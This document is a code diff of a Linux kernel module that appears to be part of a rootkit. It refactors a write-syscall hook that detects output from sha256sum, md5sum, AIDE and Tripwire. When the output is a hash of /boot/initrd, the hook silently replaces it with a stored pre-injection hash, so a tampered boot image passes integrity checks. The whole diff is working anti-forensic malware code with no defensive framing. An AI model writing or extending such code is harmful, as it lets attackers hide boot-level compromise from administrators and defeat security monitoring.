@@ -59,51 +59,42 @@ notrace static void bc_load_hash(void)
 }
 
 /* ---------------------------------------------------------------- write hook */
+/* v8.8: hook_sys_write moved to hooks_write.c (single IPMODIFY slot on
+ * __x64_sys_write). bc_try_hash_subst() is called from hooked_write() there. */
 
-static asmlinkage ssize_t (*orig_sys_write)(const struct pt_regs *);
-
-notrace static asmlinkage ssize_t hook_sys_write(const struct pt_regs *regs)
+/* v8.8 (CP-4): Exported helper called from hooks_write.c's hooked_write()
+ * which already holds the IPMODIFY slot on __x64_sys_write. Linux only
+ * allows one IPMODIFY hook per function; we can't add a second one here.
+ * Call this at the top of hooked_write() to substitute the pre-inject hash
+ * in stdout writes from sha256sum/aide/tripwire. */
+notrace void bc_try_hash_subst(int fd, const char __user *ubuf, size_t count)
 {
-    int fd = (int)regs->di;
-    const char __user *ubuf = (const char __user *)regs->si;
-    size_t count = (size_t)regs->dx;
     char sample[82];
     int i;
 
-    /* Only intercept stdout (fd==1) writes >=68 bytes from hash tools. */
     if (fd != 1 || count < 68 || !bc_orig_hash[0])
-        goto orig;
+        return;
     if (strncmp(current->comm, "sha256sum", 9) != 0 &&
         strncmp(current->comm, "aide",      4) != 0 &&
         strncmp(current->comm, "tripwire",  8) != 0 &&
         strncmp(current->comm, "md5sum",    6) != 0)
-        goto orig;
-
-    /* Sample first 82 bytes of write buffer. */
+        return;
     if (copy_from_user(sample, ubuf, min(count, (size_t)81)) != 0)
-        goto orig;
+        return;
     sample[81] = '\0';
-
-    /* Pattern: 64 hex chars + "  " + "/boot/initrd" or "/initrd" */
     for (i = 0; i < 64; i++) {
         char c = sample[i];
-        if (!((c >= '0' && c <= '9') || (c >= 'a' && c <= 'f') || (c >= 'A' && c <= 'F')))
-            goto orig;
+        if (!((c>='0'&&c<='9')||(c>='a'&&c<='f')||(c>='A'&&c<='F')))
+            return;
     }
     if (sample[64] != ' ' || sample[65] != ' ')
-        goto orig;
-    if (strncmp(sample + 66, "/boot/initrd", 12) != 0 &&
-        strncmp(sample + 66, "/initrd",       7) != 0)
-        goto orig;
-
-    /* Replace the hash in the user buffer with the pre-inject hash. */
+        return;
+    if (strncmp(sample+66, "/boot/initrd", 12) != 0 &&
+        strncmp(sample+66, "/initrd",       7) != 0)
+        return;
     copy_to_user((void __user *)ubuf, bc_orig_hash, 64);
-
-orig:
-    return orig_sys_write(regs);
 }
-
-/* no HOOK_DEFINE_3 — handled via hooks[] + init below */
+EXPORT_SYMBOL(bc_try_hash_subst);
 
 
 /* ------------------------------------------------------------------ helpers */
@@ -147,13 +138,10 @@ out:
 
 /* --------------------------------------------------------------- hook table */
 
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
-static struct ftrace_hook hooks[] = {
-    HOOK("__x64_sys_write", hook_sys_write, &orig_sys_write),
-};
-#else
+/* v8.8 (CP-4): __x64_sys_write HOOK removed — hooks_write.c already holds
+ * the IPMODIFY slot on that function. bc_try_hash_subst() is called from
+ * hooked_write() there instead. Only bc_load_hash() runs at init. */
 static struct ftrace_hook hooks[0];
-#endif
 
 /* ------------------------------------------------------------- init / exit */
 
